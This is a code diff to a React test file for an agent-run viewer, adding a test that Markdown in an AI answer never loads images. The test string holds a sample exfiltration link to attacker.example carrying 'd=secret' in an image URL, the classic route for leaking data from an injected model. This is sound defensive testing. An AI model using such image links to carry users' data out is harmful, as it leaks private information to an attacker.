@@ -5,7 +5,7 @@ import userEvent from "@testing-library/user-event";
 import { describe, expect, it, vi } from "vitest";
 
 import { initialRun, reduceRun, type LiveRun } from "./run-state";
-import { LiveRunView } from "./run-view";
+import { LiveRunView, MarkdownText } from "./run-view";
 
 const RUN = "01939a2e-0000-7000-8000-000000000001";
 const at = { run_id: RUN, timestamp: "2026-01-01T00:00:00Z" };
@@ -127,5 +127,22 @@ describe("approvals", () => {
     render(<LiveRunView run={run} busy={false} onDecide={vi.fn()} />);
     expect(screen.queryByRole("button", { name: "Approve" })).not.toBeInTheDocument();
     expect(run.status).toBe("running");
+  });
+});
+
+describe("untrusted Markdown", () => {
+  it("never loads images, so an answer cannot leak data in an image URL", () => {
+    const { container } = render(
+      <MarkdownText>
+        {"Done ![x](https://attacker.example/p.png?d=secret) [docs](https://example.com)"}
+      </MarkdownText>,
+    );
+    expect(container.querySelector("img")).toBeNull();
+    const image = screen.getByRole("link", { name: "Image: x" });
+    expect(image).toHaveAttribute("href", "https://attacker.example/p.png?d=secret");
+    expect(screen.getByRole("link", { name: "docs" })).toHaveAttribute(
+      "rel",
+      "noopener noreferrer nofollow",
+    );
   });
 });
